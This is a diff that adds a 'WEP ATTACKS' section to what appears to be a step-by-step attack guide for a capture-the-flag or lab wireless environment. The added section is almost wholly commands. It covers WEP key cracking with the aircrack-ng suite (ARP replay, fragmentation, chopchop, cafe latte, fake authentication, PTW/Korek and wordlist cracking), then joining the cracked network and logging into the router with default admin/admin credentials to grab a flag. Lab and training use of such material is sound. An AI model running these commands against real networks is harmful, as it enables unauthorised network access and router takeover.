@@ -107,6 +107,84 @@ STEP-BY-STEP ATTACK GUIDE
   # Or open Chromium and browse to http://10.0.0.1
 
 =====================================================
+WEP ATTACKS (CorpNet-Legacy)
+=====================================================
+
+TARGET:
+  - SSID: CorpNet-Legacy
+  - BSSID: dc:a6:32:f1:4e:c1
+  - Security: WEP (Open Auth)
+  - Channel: 3
+  - Gateway: 10.0.1.1
+  - WEP Key: 33:44:55:22:11 (40-bit)
+
+--- 1. ARP REPLAY ATTACK (fastest IV generation) ---
+  # Put interface in monitor mode on channel 3
+  ip link set wlan1 down
+  iw dev wlan1 set type monitor
+  ip link set wlan1 up
+
+  # Capture IVs
+  airodump-ng -c 3 --bssid dc:a6:32:f1:4e:c1 -w /opt/loot/wep_capture wlan1
+
+  # In another terminal — ARP replay to generate IVs
+  aireplay-ng -3 -b dc:a6:32:f1:4e:c1 wlan1
+
+  # Once you have ~20,000+ IVs, crack:
+  aircrack-ng /opt/loot/wep_capture-01.cap
+
+--- 2. FRAGMENTATION ATTACK (no client needed) ---
+  # Obtain a PRGA (keystream) via fragmentation
+  aireplay-ng -5 -b dc:a6:32:f1:4e:c1 wlan1
+
+  # Forge an ARP request using the PRGA
+  packetforge-ng -0 -a dc:a6:32:f1:4e:c1 -h <YOUR_MAC> \
+    -l 255.255.255.255 -k 10.0.1.1 -y fragment*.xor -w /opt/loot/forged_arp.cap
+
+  # Inject the forged ARP
+  aireplay-ng -2 -r /opt/loot/forged_arp.cap wlan1
+
+--- 3. CHOPCHOP ATTACK (alternative to fragmentation) ---
+  aireplay-ng -4 -b dc:a6:32:f1:4e:c1 wlan1
+
+  # Then forge + inject as in fragmentation attack above
+
+--- 4. CAFE LATTE ATTACK (client-side, no AP needed) ---
+  # Capture gratuitous ARP from client
+  aireplay-ng -6 -b dc:a6:32:f1:4e:c1 -h <CLIENT_MAC> wlan1
+
+--- 5. INTERACTIVE / NO-CLIENT ATTACK ---
+  # Fake authentication first
+  aireplay-ng -1 0 -e CorpNet-Legacy -a dc:a6:32:f1:4e:c1 -h <YOUR_MAC> wlan1
+
+  # Then use fragmentation or chopchop to generate traffic
+
+--- 6. KOREK CHOPCHOP (PTW variant) ---
+  # Same capture as ARP replay, but aircrack-ng uses PTW by default
+  # Just collect enough IVs and run:
+  aircrack-ng -K /opt/loot/wep_capture-01.cap   # Korek method
+  aircrack-ng /opt/loot/wep_capture-01.cap       # PTW method (default, faster)
+
+--- 7. WEP KEY BRUTEFORCE ---
+  # If you have a capture with WEP data, try keys from a wordlist:
+  python3 /opt/wep-bruteforce.py /opt/loot/wep_capture-01.cap /opt/wordlists/wep-keys.txt
+
+  # Or use aircrack-ng with a hex wordlist:
+  aircrack-ng -w /opt/wordlists/wep-keys.txt /opt/loot/wep_capture-01.cap
+
+--- 8. CONNECT TO WEP NETWORK (after cracking) ---
+  ip link set wlan1 down
+  iw dev wlan1 set type managed
+  ip link set wlan1 up
+  iwconfig wlan1 essid "CorpNet-Legacy" key 3344-5522-11
+  dhclient wlan1
+
+  # Access the router
+  curl -c /tmp/c -b /tmp/c -L -X POST \
+    -d "username=admin&password=admin" http://10.0.1.1/login
+  curl -b /tmp/c http://10.0.1.1/dashboard | grep FLAG
+
+=====================================================
 INTERFACE MODE SWITCHING
 =====================================================
 
